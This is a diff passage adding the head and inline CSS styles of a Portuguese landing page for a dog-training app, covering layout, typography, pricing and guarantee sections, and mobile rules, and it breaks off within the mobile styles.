@@ -1,0 +1,1177 @@
+<!doctype html>
+<html lang="pt-PT">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Aplicação de Adestramento para Cães</title>
+<meta name="description" content="A aplicação de adestramento para cães de todas as raças: plano de 21 dias, comandos e problemas do dia a dia com reforço positivo, adaptada ao corpo e ao ritmo de cada cão.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Bricolage+Grotesque:opsz,wght@12..96,500;12..96,600;12..96,700;12..96,800&family=DM+Sans:ital,opsz,wght@0,9..40,400;0,9..40,500;0,9..40,600;0,9..40,700;1,9..40,400&display=swap" rel="stylesheet">
+<!-- Gerado por arkka/scripts/meu-pet-lp/publish.mjs a partir de template.html + configs/salsicha.json. Não edite no B2. -->
+<style>
+  :root {
+    --creme: #F8F2E9; --creme-2: #EFE6D8; --areia: #E6D9C6;
+    --oliva: #5F6E4F; --oliva-2: #4C5A3F; --salvia: #E1E6D5; --salvia-2: #CDD6BE;
+    --terracota: #C4623A; --terracota-2: #A94F2C; --pessego: #F7DFCF; --pessego-2: #F2CDB6;
+    --verde-escuro: #1F3326; --marrom: #3A2216; --texto: #2A2622; --texto-2: #6A5F55; --linha: #CDBFAE;
+    --claro: #F6F1E7;
+    --f-display: 'Bricolage Grotesque', 'Segoe UI', system-ui, sans-serif;
+    --f-titulo: 'Bricolage Grotesque', 'Segoe UI', system-ui, sans-serif;
+    --f-rotulo: 'DM Sans', 'Segoe UI', system-ui, sans-serif;
+    --f-texto: 'DM Sans', 'Segoe UI', system-ui, sans-serif;
+    --f-mao: 'Bricolage Grotesque', 'Segoe UI', system-ui, sans-serif;
+    --raio: 18px; --larg: 1120px;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  html { scroll-behavior: smooth; }
+  body { font-family: var(--f-texto); color: var(--texto); background: var(--creme); font-size: 18px; line-height: 1.55; -webkit-font-smoothing: antialiased; }
+  img { max-width: 100%; display: block; }
+  .container { max-width: var(--larg); margin: 0 auto; padding-inline: 20px; }
+  section { padding-block: 72px; position: relative; }
+
+  /* ---------- Tipografia ---------- */
+  .kicker { font-family: var(--f-rotulo); font-size: 13px; letter-spacing: .28em; text-transform: uppercase; font-weight: 600; color: var(--verde-escuro); }
+  .kicker .tc { color: var(--terracota); }
+  h1, h2 { font-family: var(--f-display); font-weight: 800; color: var(--marrom); line-height: 1; letter-spacing: -.01em; }
+  h1 { font-size: clamp(46px, 7.4vw, 88px); }
+  h2 { font-size: clamp(34px, 5vw, 56px); }
+  h3 { font-family: var(--f-titulo); font-weight: 700; text-transform: uppercase; color: var(--verde-escuro); font-size: 27px; line-height: 1.05; }
+  .tc { color: var(--terracota); }
+  h1 .tc, h2 .tc { font-style: italic; font-weight: 700; }
+  .mao { font-family: var(--f-mao); font-weight: 700; color: var(--verde-escuro); line-height: 1.05; }
+  .sub { font-family: var(--f-rotulo); font-size: clamp(13px, 1.6vw, 16px); letter-spacing: .16em; text-transform: uppercase; font-weight: 500; color: var(--verde-escuro); line-height: 1.6; }
+  .centro { text-align: center; }
+  .centro .sub, .centro p.lead { margin-inline: auto; }
+  p.lead { font-size: 20px; color: var(--texto-2); max-width: 720px; margin-top: 18px; }
+  .cabeca { margin-bottom: 44px; }
+  .traco { display: block; width: 56px; height: 4px; background: var(--terracota); border-radius: 2px; margin: 18px auto 0; }
+
+  /* ---------- Botão ---------- */
+  .btn {
+    display: inline-flex; align-items: center; justify-content: center; gap: 10px;
+    background: var(--terracota); color: #fff; text-decoration: none; border: 0; cursor: pointer;
+    font-family: var(--f-titulo); font-weight: 800; font-size: 26px; letter-spacing: .03em; text-transform: uppercase;
+    padding: 18px 34px; border-radius: 14px; box-shadow: 0 6px 0 var(--terracota-2), 0 14px 30px rgba(196,98,58,.28);
+    transition: transform .15s, box-shadow .15s; text-align: center; line-height: 1.05;
+  }
+  .btn:hover { transform: translateY(-2px); box-shadow: 0 8px 0 var(--terracota-2), 0 18px 34px rgba(196,98,58,.34); }
+  .btn:active { transform: translateY(4px); box-shadow: 0 2px 0 var(--terracota-2); }
+  .btn svg { width: 24px; height: 24px; flex: none; }
+  .btn-nota { margin-top: 14px; font-family: var(--f-rotulo); font-size: 13.5px; color: var(--texto-2); display: flex; gap: 16px; flex-wrap: wrap; }
+  .btn-nota span { display: inline-flex; align-items: center; gap: 6px; }
+  .btn-nota svg { width: 16px; height: 16px; stroke: var(--oliva); }
+
+  .icone { width: 26px; height: 26px; fill: none; stroke: currentColor; stroke-width: 2; stroke-linecap: round; stroke-linejoin: round; flex: none; }
+
+  /* ---------- Faixa do topo ---------- */
+  .topo { background: var(--oliva); color: var(--claro); text-align: center; font-family: var(--f-rotulo); font-size: 13px; letter-spacing: .1em; text-transform: uppercase; padding: 10px 16px; font-weight: 600; }
+  .topo b { color: #fff; background: var(--terracota); padding: 1px 8px; border-radius: 6px; }
+
+  /* ---------- Hero ---------- */
+  .hero { padding-top: 48px; padding-bottom: 88px; overflow: hidden; }
+  .hero-grid { display: grid; grid-template-columns: 1.05fr .95fr; grid-template-areas: "texto mockup" "cta mockup"; column-gap: 40px; align-items: center; }
+  .hero-texto { grid-area: texto; align-self: end; }
+  .hero-cta { grid-area: cta; align-self: start; margin-top: 26px; }
+  .hero .mockup { grid-area: mockup; }
+  .hero h1 { margin-top: 18px; }
+  .hero .sub { margin-top: 20px; max-width: 540px; }
+  .hero-mao { font-size: clamp(28px, 3.2vw, 38px); margin-top: 18px; transform: rotate(-3deg); display: inline-block; }
+  .hero-mao span { color: var(--terracota-2); }
+  .hero-chips { list-style: none; display: flex; flex-wrap: wrap; gap: 8px; margin-bottom: 24px; }
+  .hero-chips li { display: inline-flex; align-items: center; gap: 6px; background: #fff; border-radius: 40px; padding: 6px 14px 6px 8px; font-family: var(--f-rotulo); font-size: 14px; font-weight: 600; color: var(--verde-escuro); }
+  .hero-chips .icone { width: 20px; height: 20px; stroke: var(--oliva); }
+  .so-desk { display: inline; }
+  .deco-linhas { position: absolute; pointer-events: none; z-index: 0; }
+  .hero .container { position: relative; z-index: 1; }
+
+  /* mockup: capa + 2 páginas */
+  .mockup { position: relative; aspect-ratio: 1 / 1.05; max-width: 540px; margin-left: auto; width: 100%; }
+  .mockup .pg { position: absolute; width: 46%; aspect-ratio: 2/3; border-radius: 8px; overflow: hidden; box-shadow: 0 24px 50px rgba(58,34,22,.25); background: var(--creme); }
+  .mockup .pg img { width: 100%; height: 100%; object-fit: cover; object-position: top; }
+  .mockup .pg-a { left: 0; top: 18%; transform: rotate(-8deg); }
+  .mockup .pg-b { right: 0; top: 20%; transform: rotate(7deg); }
+  .mockup .capa { position: absolute; left: 50%; top: 2%; width: 58%; aspect-ratio: 2/3; transform: translateX(-50%); z-index: 2; border-radius: 6px 12px 12px 6px; overflow: hidden; box-shadow: -7px 0 0 var(--oliva-2) inset, 0 30px 60px rgba(58,34,22,.35); }
+  .mockup .capa img { width: 100%; height: 100%; object-fit: cover; }
+  .selo-preco {
+    position: absolute; right: -1%; bottom: 3%; z-index: 3; width: 128px; height: 128px; border-radius: 50%;
+    background: var(--terracota); color: #fff; display: grid; place-content: center; text-align: center; transform: rotate(10deg);
+    box-shadow: 0 12px 26px rgba(196,98,58,.4); font-family: var(--f-titulo); font-weight: 800; text-transform: uppercase; line-height: 1;
+  }
+  .selo-preco small { font-size: 14px; letter-spacing: .06em; }
+  .selo-preco b { font-size: 36px; display: block; }
+
+  /* ---------- Faixa de destaques ---------- */
+  .destaques { background: var(--oliva); color: var(--claro); padding-block: 26px; position: relative; }
+  .destaques::before, .destaques::after { content: ''; position: absolute; left: 0; right: 0; height: 14px; background: var(--oliva); }
+  .destaques::before { top: -12px; clip-path: polygon(0 70%,3% 30%,7% 65%,12% 20%,18% 60%,24% 35%,30% 70%,37% 25%,44% 60%,50% 30%,57% 70%,63% 20%,70% 60%,77% 35%,84% 70%,90% 25%,96% 60%,100% 40%,100% 100%,0 100%); }
+  .destaques::after { bottom: -12px; clip-path: polygon(0 0,100% 0,100% 60%,95% 30%,89% 70%,83% 25%,76% 65%,70% 35%,63% 75%,56% 30%,49% 65%,43% 25%,36% 70%,29% 35%,22% 70%,15% 30%,9% 65%,4% 35%,0 70%); }
+  .destaques ul { list-style: none; display: grid; grid-template-columns: repeat(4, 1fr); gap: 18px; }
+  .destaques li { display: flex; align-items: center; gap: 12px; font-family: var(--f-rotulo); font-weight: 500; font-size: 15px; line-height: 1.3; }
+  .destaques li b { font-family: var(--f-display); font-size: 40px; color: #fff; line-height: 1; min-width: 50px; }
+
+  /* ---------- Dores ---------- */
+  .dores-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 18px; }
+  .dor { background: #fff; border-radius: var(--raio); padding: 24px 24px 22px; border-top: 6px solid var(--terracota); box-shadow: 0 2px 0 var(--creme-2); }
+  .dor .q { font-family: var(--f-display); font-size: 56px; color: var(--terracota); line-height: .6; height: 24px; display: block; }
+  .dor p { font-size: 18px; margin-top: 6px; }
+  .dor p b { color: var(--verde-escuro); }
+  .virada { margin-top: 40px; background: var(--pessego); border-radius: var(--raio); padding: 30px 34px; display: flex; gap: 26px; align-items: center; }
+  .virada .circ { width: 70px; height: 70px; border-radius: 50%; background: var(--terracota); color: #fff; display: grid; place-items: center; flex: none; }
+  .virada .circ .icone { width: 36px; height: 36px; }
+  .virada h3 { font-size: 32px; }
+  .virada h3 .tc { color: var(--terracota-2); }
+  .virada p { margin-top: 6px; }
+
+  /* ---------- Conceito ---------- */
+  .conceito { background: var(--salvia); }
+  .pilares { display: grid; grid-template-columns: repeat(3, 1fr); gap: 18px; }
+  .pilar { background: var(--creme); border-radius: var(--raio); padding: 26px; }
+  .pilar .topo-m { display: flex; gap: 16px; align-items: center; }
+  .pilar .ic { width: 56px; height: 56px; border-radius: 50%; display: grid; place-items: center; color: #fff; background: var(--oliva); flex: none; }
+  .pilar:nth-child(2) .ic { background: var(--terracota); }
+  .pilar h3 small { display: block; font-family: var(--f-mao); text-transform: none; font-size: 24px; color: var(--terracota-2); font-weight: 700; }
+  .pilar p { margin-top: 12px; font-size: 17px; }
+  .frase { margin: 40px auto 0; max-width: 760px; text-align: center; font-family: var(--f-mao); font-size: clamp(32px, 4.6vw, 48px); color: var(--verde-escuro); line-height: 1.1; }
+  .frase span { color: var(--terracota-2); }
+  .frase svg { width: 260px; height: 14px; margin: 6px auto 0; display: block; }
+
+  /* ---------- Plano de 21 dias ---------- */
+  .semanas { display: grid; grid-template-columns: repeat(4, 1fr); gap: 16px; }
+  .semana { background: #fff; border-radius: var(--raio); padding: 22px 18px 20px; text-align: center; border-top: 10px solid var(--c); }
+  .semana .dias { font-family: var(--f-rotulo); font-size: 12px; letter-spacing: .2em; text-transform: uppercase; color: var(--texto-2); font-weight: 600; }
+  .semana .nome { font-family: var(--f-display); font-weight: 800; font-size: 42px; color: var(--marrom); line-height: 1; margin-top: 6px; }
+  .semana .foco { font-family: var(--f-titulo); font-weight: 700; text-transform: uppercase; font-size: 22px; color: var(--verde-escuro); line-height: 1.05; margin-top: 8px; }
+  .semana .desc { font-size: 15px; color: var(--texto-2); margin-top: 8px; line-height: 1.4; }
+  .semana .pill { margin-top: 14px; display: inline-block; background: var(--c); color: #fff; border-radius: 40px; padding: 4px 16px; font-family: var(--f-titulo); font-weight: 700; text-transform: uppercase; font-size: 18px; }
+  .sem-nota { margin-top: 18px; font-size: 15px; color: var(--texto-2); text-align: center; max-width: 760px; margin-inline: auto; }
+
+  .raca-tit { margin-top: 56px; text-align: center; }
+  .raca-tit h3 { font-size: 34px; }
+  .raca-tit h3 .tc { color: var(--terracota); }
+  .janelas { display: grid; grid-template-columns: repeat(3, 1fr); gap: 0; margin-top: 22px; background: #fff; border-radius: var(--raio); overflow: hidden; }
+  .janela { padding: 26px; border-right: 1px dashed var(--linha); }
+  .janela:last-child { border-right: 0; }
+  .janela .rot { display: inline-block; font-family: var(--f-titulo); font-weight: 700; text-transform: uppercase; font-size: 18px; color: #fff; background: var(--terracota); padding: 3px 14px; border-radius: 40px; }
+  .janela:nth-child(2) .rot { background: var(--oliva); }
+  .janela:nth-child(3) .rot { background: var(--verde-escuro); }
+  .janela h3 { margin-top: 12px; font-size: 25px; }
+  .janela p { margin-top: 6px; font-size: 16px; color: var(--texto-2); }
+
+  /* ---------- O que tem dentro ---------- */
+  .dentro-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 18px; }
+  .modulo { background: #fff; border-radius: var(--raio); padding: 26px 26px 24px; display: flex; flex-direction: column; gap: 10px; }
+  .modulo .n { font-family: var(--f-display); font-weight: 800; font-size: 50px; line-height: .8; color: var(--terracota); }
+  .modulo:nth-child(even) .n { color: var(--oliva); }
+  .modulo p { font-size: 16.5px; color: var(--texto-2); }
+  .modulo.destaque { background: var(--oliva); color: var(--claro); }
+  @media (min-width: 961px) { .modulo.destaque { grid-column: span 2; } }
+  .modulo.destaque h3 { color: #fff; }
+  .modulo.destaque p { color: #E7EADF; }
+  .modulo.destaque .n { color: var(--pessego); }
+
+  /* ---------- Comandos e problemas ---------- */
+  .pratica { background: var(--verde-escuro); color: var(--claro); overflow: hidden; }
+  .pratica h2 { color: var(--claro); }
+  .pratica h2 .tc { color: #E58B62; }
+  .pratica .sub { color: #CFD6C6; }
+  .pratica .kicker { color: #B9C4B0; }
+  .cats { display: flex; flex-wrap: wrap; gap: 10px; justify-content: center; margin-bottom: 40px; }
+  .cat { border: 1.5px solid rgba(246,241,231,.35); border-radius: 40px; padding: 7px 18px; font-family: var(--f-rotulo); font-weight: 500; font-size: 14px; display: flex; gap: 8px; align-items: center; }
+  .cat b { font-family: var(--f-display); font-size: 22px; color: #E58B62; line-height: 1; }
+  .galeria { display: grid; grid-template-columns: repeat(5, 1fr); gap: 16px; }
+  .card { background: var(--creme); color: var(--texto); border-radius: var(--raio); overflow: hidden; }
+  .card img { width: 100%; aspect-ratio: 1; object-fit: cover; }
+  .card div { padding: 12px 14px 14px; }
+  .card .tag { font-family: var(--f-rotulo); font-size: 10.5px; letter-spacing: .14em; text-transform: uppercase; font-weight: 700; color: var(--terracota); }
+  .card.prob .tag { color: var(--oliva); }
+  .card h4 { font-family: var(--f-titulo); font-weight: 700; text-transform: uppercase; font-size: 20px; line-height: 1.05; color: var(--verde-escuro); margin-top: 2px; }
+  .card .mac { font-size: 13.5px; color: var(--texto-2); margin-top: 6px; line-height: 1.35; }
+  .rec-extra { display: grid; grid-template-columns: repeat(4, 1fr); gap: 16px; margin-top: 40px; }
+  .rec-extra div { display: flex; gap: 12px; align-items: flex-start; font-size: 16px; line-height: 1.4; }
+  .rec-extra b { color: #fff; }
+  .rec-extra .icone { stroke: #E58B62; margin-top: 2px; }
+
+  /* ---------- Espiada ---------- */
+  .espiada-trilho { display: grid; grid-template-columns: repeat(4, 1fr); gap: 20px; }
+  .espiada-trilho figure { background: #fff; border-radius: 14px; padding: 10px; box-shadow: 0 14px 30px rgba(58,34,22,.12); transition: transform .2s; cursor: zoom-in; }
+  .espiada-trilho figure:hover { transform: translateY(-6px) rotate(-1deg); }
+  .espiada-trilho img { border-radius: 8px; aspect-ratio: 2/3; object-fit: cover; object-position: top; width: 100%; }
+  .espiada-trilho figcaption { font-family: var(--f-titulo); font-weight: 700; text-transform: uppercase; font-size: 18px; color: var(--verde-escuro); text-align: center; padding-top: 10px; }
+  .zoom { position: fixed; inset: 0; background: rgba(31,24,18,.88); display: grid; place-items: center; z-index: 60; padding: 20px; cursor: zoom-out; }
+  .zoom img { max-height: 92vh; width: auto; border-radius: 10px; }
+
+  /* ---------- Para quem ---------- */
+  .quem { background: var(--salvia); }
+  .quem-grid { display: grid; grid-template-columns: 1.3fr 1fr; gap: 22px; }
+  .lista-box { background: var(--creme); border-radius: var(--raio); padding: 30px; }
+  .lista-box h3 { margin-bottom: 18px; }
+  .checks { list-style: none; display: grid; gap: 14px; }
+  .checks li { display: flex; gap: 12px; align-items: flex-start; font-size: 17px; line-height: 1.4; }
+  .checks li::before { content: ''; flex: none; width: 26px; height: 26px; border-radius: 50%; background: var(--oliva) url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24' fill='none' stroke='white' stroke-width='3.2' stroke-linecap='round' stroke-linejoin='round'><path d='m7 12.5 3.2 3L17 9'/></svg>") center/17px no-repeat; }
+  .lista-box.nao { background: var(--pessego); }
+  .lista-box.nao .checks li::before { background: var(--terracota) url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24' fill='none' stroke='white' stroke-width='3.2' stroke-linecap='round'><path d='M8 8l8 8M16 8l-8 8'/></svg>") center/15px no-repeat; }
+
+  /* ---------- Bônus ---------- */
+  .bonus-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 22px; }
+  .bonus { background: #fff; border-radius: var(--raio); overflow: hidden; display: flex; flex-direction: column; position: relative; }
+  .bonus .fita { position: absolute; top: 16px; left: 16px; z-index: 2; background: var(--terracota); color: #fff; font-family: var(--f-titulo); font-weight: 700; text-transform: uppercase; font-size: 18px; padding: 4px 14px; border-radius: 40px; }
+  .bonus .img { background: var(--creme-2); padding: 56px 48px 0; height: 300px; overflow: hidden; }
+  /* mini capa desenhada (provisória, até existirem as capas reais) */
+  .mini-capa { background: var(--creme); border-radius: 6px 6px 0 0; box-shadow: 0 14px 30px rgba(58,34,22,.22); transform: rotate(-2deg); aspect-ratio: 2/3; display: flex; flex-direction: column; align-items: center; text-align: center; padding: 14% 10% 0; overflow: hidden; box-shadow: -6px 0 0 var(--oliva-2) inset, 0 14px 30px rgba(58,34,22,.22); }
+  .mini-capa .mk { font-family: var(--f-rotulo); font-size: 9px; letter-spacing: .24em; text-transform: uppercase; color: var(--verde-escuro); font-weight: 600; }
+  .mini-capa .mt { font-family: var(--f-display); font-weight: 800; color: var(--marrom); font-size: 27px; line-height: .98; margin-top: 12px; }
+  .mini-capa .mt i { color: var(--terracota); font-weight: 700; }
+  .mini-capa .mc { width: 54px; height: 54px; border-radius: 50%; background: var(--terracota); color: #fff; display: grid; place-items: center; margin-top: 16px; }
+  .mini-capa .mc .icone { width: 28px; height: 28px; }
+  .mini-capa .mf { margin-top: auto; align-self: stretch; margin-inline: -12%; height: 22%; background: var(--oliva); }
+  .bonus:nth-child(2) .mini-capa .mc { background: var(--oliva); }
+  .bonus .txt { padding: 24px 26px 28px; }
+  .bonus .txt p { font-size: 16.5px; color: var(--texto-2); margin-top: 10px; }
+  .bonus .txt ul { list-style: none; margin-top: 14px; display: grid; gap: 6px; }
+  .bonus .txt li { font-size: 15px; display: flex; gap: 8px; }
+  .bonus .txt li::before { content: '→'; color: var(--terracota); font-weight: 700; }
+
+  /* ---------- Oferta ---------- */
+  .oferta { background: var(--oliva); padding-block: 88px; }
+  .oferta-card { max-width: 640px; margin: 0 auto; background: var(--creme); border-radius: 26px; padding: 44px 40px 40px; text-align: center; position: relative; box-shadow: 0 30px 70px rgba(0,0,0,.3); }
+  .oferta-card .etiqueta { position: absolute; top: -20px; left: 50%; transform: translateX(-50%); background: var(--terracota); color: #fff; font-family: var(--f-titulo); font-weight: 700; text-transform: uppercase; font-size: 20px; padding: 6px 22px; border-radius: 40px; white-space: nowrap; }
+  .oferta-card h2 { font-size: clamp(32px, 4.6vw, 46px); }
+  .inclui { list-style: none; text-align: left; margin: 28px 0; display: grid; border-top: 1px solid var(--linha); }
+  .inclui li { display: flex; gap: 14px; align-items: center; padding: 14px 4px; border-bottom: 1px solid var(--linha); font-size: 17px; }
+  .inclui li .icone { stroke: var(--oliva); width: 24px; height: 24px; }
+  .inclui li b { color: var(--verde-escuro); }
+  .inclui li .tipo { margin-left: auto; font-family: var(--f-rotulo); font-size: 11px; letter-spacing: .12em; text-transform: uppercase; font-weight: 700; color: var(--terracota); white-space: nowrap; }
+  .preco { color: var(--marrom); line-height: 1; }
+  .preco .de { font-family: var(--f-rotulo); font-size: 15px; letter-spacing: .14em; text-transform: uppercase; color: var(--texto-2); font-weight: 600; }
+  .preco .valor { font-family: var(--f-display); font-weight: 800; font-size: clamp(76px, 12vw, 104px); display: flex; align-items: flex-start; justify-content: center; gap: 6px; margin-top: 6px; }
+  .preco .valor small { font-size: 32px; margin-top: 14px; margin-right: 6px; }
+  .preco .valor .cent { font-size: 42px; margin-top: 10px; }
+  .preco .pag { font-size: 16px; color: var(--texto-2); margin-top: 8px; }
+  .oferta-card .btn { width: 100%; margin-top: 26px; font-size: 28px; padding: 22px 20px; }
+  .oferta-card .btn-nota { justify-content: center; }
+
+  /* ---------- Garantia ---------- */
+  .garantia-box { display: flex; gap: 40px; align-items: center; max-width: 880px; margin: 0 auto; background: #fff; border-radius: var(--raio); padding: 38px 44px; border: 2px dashed var(--linha); }
+  .medalha { width: 150px; height: 150px; flex: none; }
+  .medalha svg { width: 100%; height: 100%; }
+  .garantia-box h2 { font-size: clamp(30px, 4.4vw, 44px); }
+  .garantia-box p { margin-top: 12px; color: var(--texto-2); }
+  .garantia-box .sem { margin-top: 14px; font-family: var(--f-titulo); font-weight: 700; text-transform: uppercase; color: var(--terracota); font-size: 20px; letter-spacing: .04em; }
+
+  /* ---------- FAQ ---------- */
+  .faq { max-width: 820px; margin: 0 auto; display: grid; gap: 12px; }
+  .faq details { background: #fff; border-radius: 14px; padding: 0 24px; }
+  .faq summary { list-style: none; cursor: pointer; padding: 20px 0; display: flex; justify-content: space-between; gap: 16px; align-items: center; font-family: var(--f-titulo); font-weight: 700; font-size: 23px; text-transform: uppercase; color: var(--verde-escuro); line-height: 1.1; }
+  .faq summary::-webkit-details-marker { display: none; }
+  .faq summary::after { content: '+'; font-size: 34px; color: var(--terracota); line-height: 1; transition: transform .2s; flex: none; }
+  .faq details[open] summary::after { transform: rotate(45deg); }
+  .faq details p { padding-bottom: 22px; font-size: 17px; color: var(--texto-2); margin-top: -4px; }
+
+  /* ---------- Final ---------- */
+  .final { background: var(--pessego); text-align: center; }
+  .final h2 { max-width: 820px; margin: 0 auto; }
+  .final .mao { font-size: clamp(32px, 4.6vw, 46px); transform: rotate(-3deg); margin-top: 16px; display: inline-block; }
+  .final .mao span { color: var(--terracota-2); }
+  .final .btn { margin-top: 32px; }
+  .final .btn-nota { justify-content: center; }
+
+  footer { background: var(--verde-escuro); color: #B9C4B0; padding: 40px 0 110px; font-size: 14px; text-align: center; }
+  footer p + p { margin-top: 10px; }
+  footer .marca { font-family: var(--f-rotulo); font-weight: 600; font-size: 13px; letter-spacing: .26em; color: var(--claro); text-transform: uppercase; margin-bottom: 14px; }
+  footer .marca span { color: #E58B62; }
+
+  /* ---------- Barra fixa (celular) ---------- */
+  .barra { position: fixed; left: 0; right: 0; bottom: 0; z-index: 40; background: var(--creme); border-top: 1px solid var(--linha); padding: 10px 16px; display: none; align-items: center; gap: 14px; box-shadow: 0 -10px 30px rgba(58,34,22,.12); transform: translateY(110%); transition: transform .25s; }
+  .barra.on { transform: none; }
+  .barra .p { font-family: var(--f-display); font-weight: 800; color: var(--marrom); font-size: 28px; line-height: 1; white-space: nowrap; }
+  .barra .p small { display: block; font-family: var(--f-rotulo); font-size: 10.5px; font-weight: 600; letter-spacing: .1em; text-transform: uppercase; color: var(--texto-2); margin-bottom: 2px; }
+  .barra .btn { flex: 1; font-size: 21px; padding: 14px 12px; box-shadow: 0 4px 0 var(--terracota-2); }
+
+  .aviso-toast { position: fixed; left: 50%; bottom: 96px; transform: translate(-50%, 20px); opacity: 0; z-index: 70; background: var(--verde-escuro); color: var(--claro); padding: 14px 22px; border-radius: 12px; font-family: var(--f-rotulo); font-size: 14px; box-shadow: 0 14px 30px rgba(0,0,0,.25); transition: .25s; pointer-events: none; max-width: calc(100% - 32px); text-align: center; }
+  .aviso-toast.on { opacity: 1; transform: translate(-50%, 0); }
+
+  /* ---------- Revelar ao rolar ---------- */
+  .rev { opacity: 0; transform: translateY(24px); transition: opacity .6s ease, transform .6s ease; }
+  .rev.vis { opacity: 1; transform: none; }
+  @media (prefers-reduced-motion: reduce) { .rev { opacity: 1; transform: none; transition: none; } html { scroll-behavior: auto; } }
+
+  /* ---------- Responsivo ---------- */
+  html, body { overflow-x: hidden; }
+  @media (max-width: 960px) {
+    .hero-grid { grid-template-columns: 1fr; grid-template-areas: "texto" "mockup" "cta"; }
+    .hero-texto { text-align: center; }
+    .hero .sub { margin-inline: auto; }
+    .hero-cta { text-align: center; }
+    .hero-chips, .hero .btn-nota { justify-content: center; }
+    .hero .deco-linhas { display: none; }
+    .mockup { margin: 18px auto 0; max-width: 440px; }
+    .destaques ul { grid-template-columns: repeat(2, 1fr); }
+    .dores-grid, .dentro-grid, .bonus-grid { grid-template-columns: 1fr 1fr; }
+    .pilares { grid-template-columns: 1fr; }
+    .semanas { grid-template-columns: 1fr 1fr; }
+    .galeria { grid-template-columns: repeat(3, 1fr); }
+    .galeria .card:nth-child(n+7) { display: none; }
+    .espiada-trilho { grid-template-columns: repeat(2, 1fr); }
+    .rec-extra { grid-template-columns: 1fr 1fr; }
+    .quem-grid { grid-template-columns: 1fr; }
+  }
+  /* ---------- Celular ---------- */
+  @media (max-width: 640px) {
+    body { font-size: 16px; line-height: 1.5; }
+    .container { padding-inline: 16px; }
+    section { padding-block: 48px; }
+    h2 { font-size: clamp(30px, 8.6vw, 38px); }
+    h3 { font-size: 22px; }
+    .kicker { font-size: 11px; letter-spacing: .2em; }
+    .cabeca { margin-bottom: 26px; }
+    p.lead { font-size: 16px; margin-top: 12px; }
+    .so-desk { display: none; }
+    .topo { font-size: 11.5px; padding: 8px 12px; }
+
+    .btn { width: 100%; font-size: 22px; padding: 17px 16px; min-height: 58px; }
+    .btn-nota { font-size: 12px; gap: 12px; justify-content: center; margin-top: 12px; }
+
+    .hero { padding-top: 22px; padding-bottom: 40px; }
+    .hero h1 { font-size: clamp(40px, 12vw, 52px); margin-top: 10px; }
+    .hero .sub { font-size: 12.5px; letter-spacing: .08em; margin-top: 12px; max-width: 340px; }
+    .hero-mao { font-size: 26px; margin-top: 10px; }
+    .mockup { max-width: 340px; margin-top: 10px; }
+    .selo-preco { width: 92px; height: 92px; right: 0; bottom: 4%; }
+    .selo-preco b { font-size: 25px; }
+    .selo-preco small { font-size: 11px; }
+    .hero-cta { margin-top: 18px; }
+    .hero-chips { gap: 6px; margin-bottom: 16px; }
+    .hero-chips li { font-size: 12.5px; padding: 5px 11px 5px 6px; }
+    .hero-chips .icone { width: 17px; height: 17px; }
+
+    .destaques { padding-block: 20px; }
+    .destaques ul { gap: 12px 10px; }
+    .destaques li { font-size: 12.5px; gap: 8px; }
+    .destaques li b { font-size: 30px; min-width: 38px; }
+
+    .dores-grid { grid-template-columns: 1fr; gap: 10px; }
+    .dor { border-top: 0; border-left: 5px solid var(--terracota); padding: 14px 16px; border-radius: 12px; }
+    .dor .q { display: none; }
+    .dor p { font-size: 15.5px; margin: 0; }
+    .virada { align-items: flex-start; padding: 20px 18px; gap: 14px; margin-top: 22px; }
+    .virada .circ { width: 46px; height: 46px; }
+    .virada .circ .icone { width: 24px; height: 24px; }
+    .virada h3 { font-size: 23px; }
+    .virada p { font-size: 15px; }
+
+    .pilares { gap: 10px; }
+    .pilar { padding: 16px 18px; }
+    .pilar .ic { width: 44px; height: 44px; }
+    .pilar .ic .icone { width: 22px; height: 22px; }
+    .pilar h3 small { font-size: 20px; }
+    .pilar p { font-size: 15px; margin-top: 8px; }
+    .frase { font-size: 30px; margin-top: 24px; }
+    .frase svg { width: 200px; }
+
+    .semanas { gap: 10px; }
+    .semana { padding: 14px 10px; border-top-width: 7px; border-radius: 14px; }
+    .semana .nome { font-size: 30px; }
+    .semana .foco { font-size: 18px; }
+    .semana .desc { font-size: 13px; }
+    .semana .pill { font-size: 15px; margin-top: 8px; padding: 2px 12px; }
+    .sem-nota { font-size: 13.5px; }
+    .raca-tit { margin-top: 36px; }
+    .raca-tit h3 { font-size: 26px; }
+    .janelas { grid-template-columns: 1fr; }
+    .janela { border-right: 0; border-bottom: 1px dashed var(--linha); padding: 16px 18px; }
+    .janela h3 { font-size: 21px; margin-top: 8px; }
+    .janela p { font-size: 14.5px; }
+
+    .dentro-grid { grid-template-columns: 1fr; gap: 10px; }
+    .modulo { display: grid; grid-template-columns: 48px 1fr; column-gap: 12px; row-gap: 4px; padding: 16px; }
+    .modulo .n { grid-row: span 2; font-size: 38px; }
+    .modulo h3 { font-size: 20px; }
+    .modulo p { font-size: 14.5px; }
+
+    .cats, .galeria, .espiada-trilho {
+      display: flex; flex-wrap: nowrap; overflow-x: auto; scroll-snap-type: x mandatory;
+      margin-inline: -16px; padding-inline: 16px; scroll-padding-inline: 16px;
+      -webkit-overflow-scrolling: touch; scrollbar-width: none;
+    }
+    .cats::-webkit-scrollbar, .galeria::-webkit-scrollbar, .espiada-trilho::-webkit-scrollbar { display: none; }
+    .cats { justify-content: flex-start; gap: 8px; margin-bottom: 20px; padding-bottom: 2px; }
+    .cat { flex: none; font-size: 12.5px; padding: 5px 14px; }
+    .cat b { font-size: 19px; }
+    .galeria { gap: 12px; padding-bottom: 6px; }
+    .galeria .card, .galeria .card:nth-child(n) { display: block; flex: 0 0 62%; scroll-snap-align: start; }
+    .card h4 { font-size: 18px; }
+    .espiada-trilho { gap: 14px; padding-bottom: 20px; }
+    .espiada-trilho figure { flex: 0 0 68%; scroll-snap-align: center; }
+    .deslize { display: flex; }
+    .rec-extra { grid-template-columns: 1fr 1fr; gap: 12px; margin-top: 18px; }
+    .rec-extra div { font-size: 13.5px; gap: 8px; }
+    .rec-extra .icone { width: 20px; height: 20px; }
+
